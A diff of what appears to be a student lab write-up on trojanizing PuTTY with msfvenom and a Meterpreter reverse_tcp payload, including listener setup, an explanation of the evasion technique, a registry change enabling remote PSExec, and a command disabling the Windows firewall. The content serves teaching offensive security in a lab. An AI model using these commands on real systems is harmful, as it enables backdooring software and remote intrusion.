@@ -202,18 +202,12 @@ msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=<ATTACK_VM_IP> LPORT=<PORT
 ```
 <img width="473" height="163" alt="image" src="https://github.com/user-attachments/assets/b7f89876-849e-4c19-b1ba-6f0af985e194" />
 
->TODO: caption (msfvenom commands used to embed the payload — required deliverable #1)
->(`-x` specifies the legitimate template exe, `-k` keeps its original functionality intact by running the payload in a separate thread)
-
 ```
 # flags to know
 -x - use the real putty.exe as the template
 -k - keeps the original execution untouched to not disturb operability
 -o - output the backdoored binary
 ```
-
-**Video (required deliverable #1 — the Metasploit commands used to embed the payload):**
-<!-- paste video embed/link here -->
  
 ### Set up the Metasploit listener
  
@@ -242,24 +236,22 @@ sessions -i <SESSION_ID>
 getuid
 ```
 <img width="459" height="311" alt="image" src="https://github.com/user-attachments/assets/819087a3-acf8-46cc-b11a-fbe244b07ead" />
->TODO: caption (Meterpreter session established when executing the backdoored program — required deliverable #2)
 
-**Video (required deliverable #2 — the Meterpreter session being established when executing the backdoored program):**
-<!-- paste video embed/link here -->
- 
 ### Verify original functionality still works
  
 Demonstrate the backdoored application still performs its normal function (e.g., PuTTY still connects to an SSH server).
  
 <img width="422" height="409" alt="image" src="https://github.com/user-attachments/assets/2064e991-14df-4575-b09e-1829e5a86162" />
->TODO: caption (original program still functions correctly — required deliverable #3)
 
-**Video (required deliverable #3 — the original program still functions correctly):**
-<!-- paste video embed/link here -->
+Video showing:
+> the Metasploit commands used to embed the payload, 
+> the Meterpreter session being established when executing the backdoored program, 
+> the original program still functions correctly (for example, if you backdoor putty, then show that it can still connect to an SSH server). 
+ 
  
 ### Explanation: How this technique achieves persistence and evasion
  
-`msfvenom`'s `-x` flag wraps the Meterpreter payload around a legitimate template executable, and `-k` ("keep") launches that payload on its own thread separate from the original program's main execution path. The result is a single file that, when run, does two things at once: it executes the real application exactly as the user expects, and it silently spawns a reverse connection back to the attacker's listener in the background. This is evasive because there's no separate suspicious file for the user to notice. The malicious functionality rides inside software the user already trusts and runs. It's not "persistence" in the sense of surviving reboot on its own (that would require an additional mechanism like a scheduled task or registry Run key), but every time the user launches the trojanized app, the attacker gets a fresh opportunity for a callback, which is functionally similar to persistence as long as the user keeps using that program.
+`msfvenom`'s `-x` flag wraps the Meterpreter payload around a legitimate template executable, and `-k` ("keep") launches that payload on its own thread separate from the original program's main execution path. The result is a single file that, when run, does two things at once: it executes the real application exactly as the user expects, and it silently spawns a reverse connection back to the attacker's listener in the background. This is evasive because there's no separate suspicious file for the user to notice. The maliciousness rides inside software the user already runs. It's not "persistence" in the sense of surviving reboot on its own, but every time the user launches the trojan app, the attacker gets a fresh opportunity for a callback, which is functionally similar to persistence as long as the user keeps using that program.
  
 ### Kill session and restart listener
  
@@ -296,8 +288,8 @@ Add the required registry key on the Windows 10 VM to allow PSExec (non-admin to
 ```cmd
 REG ADD HKLM\SOFTWARE\Microsoft\Windows\CurrentVersion\Policies\system /v LocalAccountTokenFilterPolicy /t REG_DWORD /d 1 /f
 ```
-<img width="" height="" alt="image" src="" />
->TODO: caption (registry key added)
+
+<img width="989" height="66" alt="image" src="https://github.com/user-attachments/assets/eecd1a9b-4855-45dc-968f-dd78b0d30577" />
  
 ```cmd
 netsh advfirewall set allprofiles state off
